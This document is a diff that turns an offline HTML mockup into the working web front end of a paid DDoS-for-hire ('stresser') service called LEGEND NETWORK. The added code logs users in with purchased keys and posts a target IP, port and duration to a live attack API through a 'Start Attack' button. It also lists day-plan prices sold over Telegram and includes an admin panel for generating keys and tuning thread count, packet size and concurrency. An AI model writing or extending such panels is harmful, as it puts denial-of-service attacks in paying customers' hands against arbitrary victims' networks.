@@ -1,4 +1,347 @@
 <!DOCTYPE html>
-<html lang="en"><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width, initial-scale=1"><title>Legend Network | Demo</title><style>
-*{box-sizing:border-box}body{margin:0;background:radial-gradient(ellipse at 80% 0,#35105b,transparent 55%),#090711;color:#f7efff;font:16px system-ui,sans-serif;min-height:100vh}header{text-align:center;padding:40px 20px}h1{font-size:clamp(32px,6vw,72px);font-style:italic;margin:0;letter-spacing:3px;background:linear-gradient(#fff,#b66cff);background-clip:text;color:transparent}header p{color:#c5a9df}.layout{display:grid;grid-template-columns:220px 1fr;gap:24px;max-width:1200px;margin:auto;padding:20px}aside,section,.stat{background:#100b1de8;border:1px solid #7936ad;border-radius:18px;box-shadow:0 0 24px #a020f022;padding:24px}aside div{padding:16px;color:#d7c4e9}aside div.active{background:linear-gradient(90deg,#7620b7,#36124f);border-radius:10px}h2{margin-top:0}label{display:block;margin:18px 0 8px}input{width:100%;padding:15px;background:#0b0814;border:1px solid #663694;border-radius:10px;color:white;font:inherit}button{width:100%;margin-top:24px;padding:18px;border:1px solid #db9aff;border-radius:12px;background:linear-gradient(100deg,#a52aff,#49116e);color:white;font:bold 19px system-ui;box-shadow:0 0 22px #a52aff77;cursor:pointer}.fields{display:grid;grid-template-columns:2fr 1fr;gap:15px}.stats{display:grid;grid-template-columns:repeat(3,1fr);gap:12px;margin-top:20px}.stat{text-align:center;padding:16px;color:#dcb5ff}small,#status{color:#c5a9df}footer{text-align:center;padding:24px;color:#9985ad}@media(max-width:650px){.layout{grid-template-columns:1fr}aside{display:flex;overflow:auto;padding:8px}aside div{white-space:nowrap}.stats{grid-template-columns:1fr}header{padding:24px 10px}}
-.plans{margin-top:0}[hidden]{display:none!important}aside .navlink{display:block;cursor:pointer}.plan-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(145px,1fr));gap:14px;margin-top:20px}.plan{border:1px solid #7936ad;border-radius:14px;padding:20px;background:linear-gradient(145deg,#241039,#100b1d);text-align:center}.plan strong{display:block;font-size:26px;color:#e1b5ff;margin:12px 0}.plan small{font-size:12px}.navlink{color:inherit;text-decoration:none}</style></head><body><header><div style="font-size:40px;color:#d9a2ff">♛</div><h1>LEGEND NETWORK</h1><p>Network Testing Interface · Visual Demo</p></header><main class="layout"><aside><div class="active" id="dashboardNav"><a class="navlink" href="#dashboard">⌂ Dashboard</a></div><div id="plansNav"><a class="navlink" href="#plans">♛ Subscription Plans</a></div><div>◈ Overview</div><div>▤ Test History</div><div>⚙ Settings</div></aside><article><div id="dashboard"><section><h2>⚡ Test Simulation</h2><small>Offline preview — no traffic is generated.</small><form id="demo"><div class="fields"><div><label for="ip">IP Address / Host</label><input id="ip" placeholder="192.0.2.1" required></div><div><label for="port">Port</label><input id="port" type="number" min="1" max="65535" placeholder="443" required></div></div><label for="duration">Time (Seconds)</label><input id="duration" type="number" min="1" placeholder="60" required><button>⚡ Start Demo</button><p id="status" role="status" aria-live="polite"></p></form></section><div class="stats"><div class="stat">◈ Offline simulation</div><div class="stat">⚡ No network traffic</div><div class="stat">✓ Demo mode</div></div></div><section class="plans" id="plans" hidden><h2>♛ Subscription Plans</h2><small>Illustrative pricing for authorized network testing. Static design preview — purchases are not enabled.</small><div class="plan-grid"><div class="plan"><b>1 Day</b><strong>150 💵</strong><small>Preview only</small></div><div class="plan"><b>2 Days</b><strong>200 💵</strong><small>Preview only</small></div><div class="plan"><b>3 Days</b><strong>280 💵</strong><small>Preview only</small></div><div class="plan"><b>4 Days</b><strong>360 💵</strong><small>Preview only</small></div><div class="plan"><b>5 Days</b><strong>450 💵</strong><small>Preview only</small></div><div class="plan"><b>6 Days</b><strong>500 💵</strong><small>Preview only</small></div><div class="plan"><b>7 Days</b><strong>550 💵</strong><small>Preview only</small></div><div class="plan"><b>15 Days</b><strong>1,300 💵</strong><small>Preview only</small></div><div class="plan"><b>30 Days</b><strong>2,000 💵</strong><small>Preview only</small></div></div></section></article></main><footer>LEGEND NETWORK · Static UI concept</footer><script>document.getElementById('demo').addEventListener('submit',e=>{e.preventDefault();document.getElementById('status').textContent='Demo completed. No network traffic was sent.';});function showPage(){const plans=location.hash==='#plans';document.getElementById('dashboard').hidden=plans;document.getElementById('plans').hidden=!plans;document.getElementById('dashboardNav').classList.toggle('active',!plans);document.getElementById('plansNav').classList.toggle('active',plans);}window.addEventListener('hashchange',showPage);showPage();</script></body></html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>LEGEND NETWORK</title>
+<style>
+*{box-sizing:border-box}
+body{margin:0;background:radial-gradient(ellipse at 80% 0,#35105b,transparent 55%),#090711;color:#f7efff;font:16px system-ui,sans-serif;min-height:100vh}
+header{text-align:center;padding:34px 20px}
+h1{font-size:clamp(30px,6vw,66px);font-style:italic;margin:0;letter-spacing:3px;background:linear-gradient(#fff,#b66cff);background-clip:text;color:transparent}
+header p{color:#c5a9df;margin:6px}
+.wrap{max-width:1050px;margin:auto;padding:20px}
+.card{background:#100b1de8;border:1px solid #7936ad;border-radius:18px;box-shadow:0 0 24px #a020f022;padding:24px}
+label{display:block;margin:16px 0 8px;color:#dcb5ff;font-size:14px}
+input{width:100%;padding:15px;background:#0b0814;border:1px solid #663694;border-radius:10px;color:#fff;font:inherit}
+button{width:100%;margin-top:22px;padding:17px;border:1px solid #db9aff;border-radius:12px;background:linear-gradient(100deg,#a52aff,#49116e);color:#fff;font:bold 18px system-ui;box-shadow:0 0 22px #a52aff77;cursor:pointer}
+button:disabled{opacity:.5;cursor:not-allowed}
+.fields{display:grid;grid-template-columns:2fr 1fr;gap:14px}
+.tabs{display:flex;gap:8px;flex-wrap:wrap;margin-bottom:18px}
+.tab{padding:10px 16px;border:1px solid #4a2368;border-radius:10px;background:#150d24;cursor:pointer;font-size:14px;color:#c9aee3}
+.tab.on{background:linear-gradient(90deg,#7620b7,#36124f);color:#fff;border-color:#a45cff}
+.stats{display:grid;grid-template-columns:repeat(3,1fr);gap:12px;margin-top:18px}
+.stat{background:#100b1d;border:1px solid #4a2368;border-radius:14px;padding:16px;text-align:center;color:#dcb5ff;font-size:14px}
+.stat b{display:block;font-size:22px;color:#fff;margin-top:6px}
+small,.muted{color:#a891bd}
+.row{display:flex;justify-content:space-between;padding:11px 0;border-bottom:1px solid #26163a;font-size:14px}
+.ok{color:#5ef08a}.bad{color:#ff6b6b}.warn{color:#ffc857}
+table{width:100%;border-collapse:collapse;font-size:13px;margin-top:12px}
+th,td{text-align:left;padding:9px;border-bottom:1px solid #26163a}
+th{color:#c9aee3;font-weight:600}
+[hidden]{display:none!important}
+.plan-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(140px,1fr));gap:12px;margin-top:16px}
+.plan{border:1px solid #7936ad;border-radius:14px;padding:18px;background:linear-gradient(145deg,#241039,#100b1d);text-align:center;text-decoration:none;color:inherit;display:block;cursor:pointer;transition:border-color .15s,box-shadow .15s}
+.plan:hover{border-color:#db9aff;box-shadow:0 0 18px #a52aff55}
+.plan strong{display:block;font-size:24px;color:#e1b5ff;margin:10px 0}
+.dm{display:block;text-align:center;margin-top:16px;padding:15px;border:1px solid #db9aff;border-radius:12px;background:#1b0f2b;color:#f7efff;text-decoration:none;font-weight:600}
+.dm:hover{background:#26123d}
+.chip{display:inline-block;border:1px solid #7936ad;border-radius:8px;padding:3px 9px;margin:3px;font-size:13px}
+footer{text-align:center;padding:26px;color:#7d6b91;font-size:13px}
+@media(max-width:650px){.fields{grid-template-columns:1fr}.stats{grid-template-columns:1fr}}
+</style>
+</head>
+<body>
+<header><div style="font-size:38px;color:#d9a2ff">♛</div><h1>LEGEND NETWORK</h1><p>Network Testing Console</p></header>
+
+<div class="wrap" id="loginView">
+  <div class="card" style="max-width:440px;margin:auto">
+    <h2 style="margin-top:0">🔐 Access Key</h2>
+    <small>Bot ya panel — dono me same key chalti hai.</small>
+    <label for="keyIn">Your Key</label>
+    <input id="keyIn" placeholder="XXXXXXXXXX" autocomplete="off">
+    <button id="loginBtn">Enter Console</button>
+    <p id="loginMsg" class="bad" role="status"></p>
+  </div>
+  <div class="card" style="margin-top:20px">
+    <h2 style="margin-top:0">♛ Plans</h2>
+    <div class="plan-grid" id="planGrid"></div>
+    <a class="dm" href="https://t.me/LEGEND_BLACKHATZ" target="_blank" rel="noopener">💬 DM Owner on Telegram</a>
+  </div>
+</div>
+
+<div class="wrap" id="appView" hidden>
+  <div class="tabs">
+    <div class="tab on" data-tab="dash">⚡ Attack</div>
+    <div class="tab" data-tab="prof">👤 Profile</div>
+    <div class="tab" data-tab="hist">▤ History</div>
+    <div class="tab" data-tab="adm" id="admTab" hidden>⚙ Admin</div>
+    <div class="tab" data-tab="out">⎋ Logout</div>
+  </div>
+
+  <div id="tab-dash" class="card">
+    <h2 style="margin-top:0">⚡ Launch Test</h2>
+    <small id="statusLine">syncing…</small>
+    <form id="atkForm">
+      <div class="fields">
+        <div><label for="ip">IP / Host</label><input id="ip" placeholder="52.1.2.3" required></div>
+        <div><label for="port">Port</label><input id="port" type="number" min="1" max="65535" placeholder="80" required></div>
+      </div>
+      <label for="dur">Duration (seconds)</label>
+      <input id="dur" type="number" min="1" placeholder="60" required>
+      <button id="atkBtn">⚡ Start Attack</button>
+    </form>
+    <p id="atkMsg" role="status"></p>
+    <div style="margin-top:14px"><small>Blocked ports:</small><div id="portChips"></div></div>
+    <div class="stats">
+      <div class="stat">Engine<b id="sOnline">—</b></div>
+      <div class="stat">Running<b id="sRun">—</b></div>
+      <div class="stat">Queued<b id="sQue">—</b></div>
+    </div>
+    <a class="dm" href="https://t.me/LEGEND_BLACKHATZ" target="_blank" rel="noopener">💬 Need help? DM Owner</a>
+  </div>
+
+  <div id="tab-prof" class="card" hidden>
+    <h2 style="margin-top:0">👤 Profile</h2>
+    <div class="row"><span>Plan</span><b id="pPlan">—</b></div>
+    <div class="row"><span>Expires In</span><b id="pLeft">—</b></div>
+    <div class="row"><span>Expiry Date</span><b id="pDate">—</b></div>
+    <div class="row"><span>Points</span><b id="pPts">—</b></div>
+    <div class="row"><span>Role</span><b id="pRole">—</b></div>
+    <a class="dm" href="https://t.me/LEGEND_BLACKHATZ" target="_blank" rel="noopener">💬 Renew Plan</a>
+  </div>
+
+  <div id="tab-hist" class="card" hidden>
+    <h2 style="margin-top:0">▤ Test History</h2>
+    <table><thead><tr><th>Target</th><th>Dur</th><th>Status</th><th>Time</th></tr></thead><tbody id="histBody"></tbody></table>
+  </div>
+
+  <div id="tab-adm" class="card" hidden>
+    <h2 style="margin-top:0">⚙ Admin</h2>
+    <label>Generate Key</label>
+    <div class="fields">
+      <div><input id="gDays" type="number" min="1" placeholder="days" value="1"></div>
+      <div><input id="gUses" type="number" min="1" placeholder="max uses" value="1"></div>
+    </div>
+    <input id="gCustom" placeholder="custom code (optional)" style="margin-top:10px">
+    <button id="gBtn">Generate</button>
+    <p id="gMsg" class="ok"></p>
+
+    <label style="margin-top:24px">Tuning</label>
+    <div class="fields">
+      <div><input id="tThreads" type="number" placeholder="threads"></div>
+      <div><input id="tByte" type="number" placeholder="byte size"></div>
+    </div>
+    <div class="fields" style="margin-top:10px">
+      <div><input id="tDur" type="number" placeholder="max duration"></div>
+      <div><input id="tConc" type="number" placeholder="max concurrent"></div>
+    </div>
+    <button id="tBtn">Save Tuning</button>
+    <p id="tMsg" class="ok"></p>
+
+    <label style="margin-top:24px">Blocked Ports</label>
+    <div id="bPorts" style="margin-bottom:10px"></div>
+    <div class="fields">
+      <div><input id="bPort" type="number" placeholder="port"></div>
+      <div><button id="bPortBtn" style="margin-top:0">Toggle</button></div>
+    </div>
+
+    <label style="margin-top:16px">Blocked IP / CIDR</label>
+    <div id="bIps" style="max-height:170px;overflow:auto;font-size:13px"></div>
+    <div class="fields" style="margin-top:8px">
+      <div><input id="bIp" placeholder="1.2.3.0/24"></div>
+      <div><button id="bIpBtn" style="margin-top:0">Add</button></div>
+    </div>
+    <button id="bToggle">IP Block: —</button>
+    <p id="bMsg" class="ok"></p>
+
+    <label style="margin-top:24px">All Keys</label>
+    <table><thead><tr><th>Code</th><th>Days</th><th>Uses</th><th>State</th></tr></thead><tbody id="keysBody"></tbody></table>
+  </div>
+
+  <div id="tab-out" class="card" hidden>
+    <h2 style="margin-top:0">Logout</h2>
+    <p class="muted">Session device par save hai. Key safe rakho.</p>
+    <button id="outBtn">Log Out</button>
+  </div>
+</div>
+
+<footer>LEGEND NETWORK · Engine v2</footer>
+
+<script>
+const API = 'https://legend-core.kumarankush71178.workers.dev';
+const OWNER = 'https://t.me/LEGEND_BLACKHATZ';
+const PLANS = [[1,150],[2,200],[3,280],[4,360],[5,450],[6,500],[7,550],[15,1300],[30,2000]];
+const $ = id => document.getElementById(id);
+let TOKEN = localStorage.getItem('lg_token') || '';
+let PROFILE = null, TIMER = null, BLOCKS = { ports: [], ips: [], enforce_ip_block: 1 };
+
+$('planGrid').innerHTML = PLANS
+  .map(([d,p]) => `<a class="plan" href="${OWNER}" target="_blank" rel="noopener"
+      data-plan="${d} Day Plan - ${p} 💵"><b>${d} Day${d>1?'s':''}</b><strong>${p} 💵</strong>
+      <small>Tap to DM</small></a>`).join('');
+
+document.querySelectorAll('.plan').forEach(el => el.onclick = () => {
+  navigator.clipboard?.writeText(`Hi, ${el.dataset.plan} chahiye`).catch(() => {});
+});
+
+const api = async (path, opts = {}) => {
+  const r = await fetch(API + path, {
+    ...opts,
+    headers: { 'content-type': 'application/json', ...(TOKEN ? { authorization: 'Bearer ' + TOKEN } : {}), ...(opts.headers || {}) },
+  });
+  return { code: r.status, body: await r.json().catch(() => ({})) };
+};
+
+const fmt = ms => {
+  if (ms <= 0) return 'Expired';
+  const d = Math.floor(ms / 864e5), h = Math.floor(ms % 864e5 / 36e5), m = Math.floor(ms % 36e5 / 6e4);
+  return `${d}D ${h}H ${m}M`;
+};
+
+async function boot() {
+  if (!TOKEN) return;
+  const { code, body } = await api('/api/me');
+  if (code !== 200) { logout(); return; }
+  PROFILE = body.profile;
+  $('loginView').hidden = true; $('appView').hidden = false;
+  $('admTab').hidden = !PROFILE.admin;
+  renderProfile(); loadBlocksPublic(); pollStatus();
+  TIMER = setInterval(pollStatus, 4000);
+}
+
+function renderProfile() {
+  const left = PROFILE.expiry - Date.now();
+  $('pPlan').textContent = PROFILE.plan_days ? PROFILE.plan_days + ' Day Plan' : 'Trial';
+  $('pLeft').textContent = fmt(left);
+  $('pLeft').className = left > 0 ? 'ok' : 'bad';
+  $('pDate').textContent = new Date(PROFILE.expiry).toLocaleString();
+  $('pPts').textContent = PROFILE.points || 0;
+  $('pRole').textContent = PROFILE.admin ? 'Admin' : 'User';
+}
+
+async function loadBlocksPublic() {
+  const { body } = await api('/api/blocks');
+  BLOCKS = body;
+  $('portChips').innerHTML = (body.ports || []).map(p => `<span class="chip">${p}</span>`).join('') || '<small>none</small>';
+}
+
+async function pollStatus() {
+  if (!TOKEN) return;
+  const { body } = await api('/api/status');
+  $('sOnline').textContent = body.online ? 'ONLINE' : 'OFFLINE';
+  $('sOnline').className = body.online ? 'ok' : 'bad';
+  $('sRun').textContent = body.running ?? '—';
+  $('sQue').textContent = body.queued ?? '—';
+  $('statusLine').textContent = body.online
+    ? `Engine live · max ${body.max_concurrent} parallel · ${body.max_duration}s max`
+    : 'Engine offline — VPS check karo';
+  renderProfile();
+}
+
+$('loginBtn').onclick = async () => {
+  const key = $('keyIn').value.trim();
+  if (!key) return;
+  $('loginMsg').textContent = 'checking…';
+  const { code, body } = await api('/api/login', { method: 'POST', body: JSON.stringify({ key }) });
+  if (code !== 200) { $('loginMsg').textContent = body.error || 'login failed'; return; }
+  TOKEN = body.token;
+  localStorage.setItem('lg_token', TOKEN);
+  $('loginMsg').textContent = '';
+  boot();
+};
+
+$('atkForm').onsubmit = async e => {
+  e.preventDefault();
+  const ip = $('ip').value.trim(), port = +$('port').value;
+  if ((BLOCKS.ports || []).includes(port)) {
+    $('atkMsg').className = 'warn';
+    $('atkMsg').textContent = `⚠️ Port ${port} blocked list me hai`;
+  }
+  $('atkBtn').disabled = true;
+  const { code, body } = await api('/api/attack', {
+    method: 'POST', body: JSON.stringify({ ip, port, duration: +$('dur').value }),
+  });
+  $('atkBtn').disabled = false;
+  if (code !== 200) { $('atkMsg').className = 'bad'; $('atkMsg').textContent = body.error || 'failed'; return; }
+  $('atkMsg').className = 'ok';
+  $('atkMsg').textContent = `✅ Queued — position ${body.position}`;
+  pollStatus();
+};
+
+document.querySelectorAll('.tab').forEach(t => t.onclick = () => {
+  document.querySelectorAll('.tab').forEach(x => x.classList.remove('on'));
+  t.classList.add('on');
+  ['dash','prof','hist','adm','out'].forEach(k => $('tab-' + k).hidden = k !== t.dataset.tab);
+  if (t.dataset.tab === 'hist') loadHist();
+  if (t.dataset.tab === 'adm') { loadKeys(); loadBlocksAdmin(); }
+});
+
+async function loadHist() {
+  const { body } = await api('/api/history');
+  $('histBody').innerHTML = (body.items || []).map(i =>
+    `<tr><td>${i.ip}:${i.port}</td><td>${i.duration}s</td>
+     <td class="${i.status === 'done' ? 'ok' : i.status === 'failed' ? 'bad' : 'warn'}">${i.status}</td>
+     <td>${new Date(i.created_at).toLocaleTimeString()}</td></tr>`).join('') || '<tr><td colspan="4" class="muted">No tests yet</td></tr>';
+}
+
+async function loadKeys() {
+  const { body } = await api('/api/admin/keys');
+  $('keysBody').innerHTML = (body.items || []).map(k =>
+    `<tr><td>${k.code}</td><td>${k.plan_days}</td><td>${k.uses}/${k.max_uses}</td>
+     <td class="${k.revoked ? 'bad' : k.expiry_date > Date.now() ? 'ok' : 'warn'}">${k.revoked ? 'revoked' : k.expiry_date > Date.now() ? 'active' : 'expired'}</td></tr>`).join('');
+}
+
+async function loadBlocksAdmin() {
+  const { body } = await api('/api/blocks');
+  BLOCKS = body;
+  $('bPorts').innerHTML = (body.ports || []).map(p => `<span class="chip">${p}</span>`).join('') || '<small>none</small>';
+  $('bIps').innerHTML = (body.ips || []).map(i =>
+    `<div class="row"><span>${i.cidr} <small>${i.note || ''}</small></span><span class="bad" data-del="${i.cidr}" style="cursor:pointer">✕</span></div>`
+  ).join('') || '<small>none</small>';
+  $('bToggle').textContent = 'IP Block: ' + (body.enforce_ip_block ? 'ON' : 'OFF');
+  document.querySelectorAll('[data-del]').forEach(el => el.onclick = async () => {
+    await api('/api/admin/blockip', { method: 'POST', body: JSON.stringify({ cidr: el.dataset.del, action: 'del' }) });
+    loadBlocksAdmin(); loadBlocksPublic();
+  });
+}
+
+$('bPortBtn').onclick = async () => {
+  const port = +$('bPort').value; if (!port) return;
+  const r = await api('/api/admin/blockport', { method: 'POST', body: JSON.stringify({ port }) });
+  $('bMsg').textContent = r.body.ok ? 'saved' : (r.body.error || 'failed');
+  loadBlocksAdmin(); loadBlocksPublic();
+};
+
+$('bIpBtn').onclick = async () => {
+  const cidr = $('bIp').value.trim(); if (!cidr) return;
+  const r = await api('/api/admin/blockip', { method: 'POST', body: JSON.stringify({ cidr }) });
+  $('bMsg').textContent = r.body.ok ? 'added' : (r.body.error || 'failed');
+  $('bIp').value = ''; loadBlocksAdmin();
+};
+
+$('bToggle').onclick = async () => {
+  const on = $('bToggle').textContent.includes('OFF');
+  await api('/api/admin/ipblock', { method: 'POST', body: JSON.stringify({ on }) });
+  loadBlocksAdmin();
+};
+
+$('gBtn').onclick = async () => {
+  const { body } = await api('/api/admin/gen', {
+    method: 'POST',
+    body: JSON.stringify({ days: +$('gDays').value, max_uses: +$('gUses').value, custom: $('gCustom').value.trim() }),
+  });
+  $('gMsg').textContent = body.ok ? `Key: ${body.code}` : (body.error || 'failed');
+};
+
+$('tBtn').onclick = async () => {
+  const body = {};
+  if ($('tThreads').value) body.threads = +$('tThreads').value;
+  if ($('tByte').value) body.byte_size = +$('tByte').value;
+  if ($('tDur').value) body.max_duration = +$('tDur').value;
+  if ($('tConc').value) body.max_concurrent = +$('tConc').value;
+  const r = await api('/api/admin/settings', { method: 'POST', body: JSON.stringify(body) });
+  $('tMsg').textContent = r.body.ok ? 'saved' : (r.body.error || 'failed');
+};
+
+$('outBtn').onclick = logout;
+function logout() {
+  localStorage.removeItem('lg_token');
+  TOKEN = ''; clearInterval(TIMER);
+  $('appView').hidden = true; $('loginView').hidden = false;
+}
+
+boot();
+</script>
+</body>
+</html>
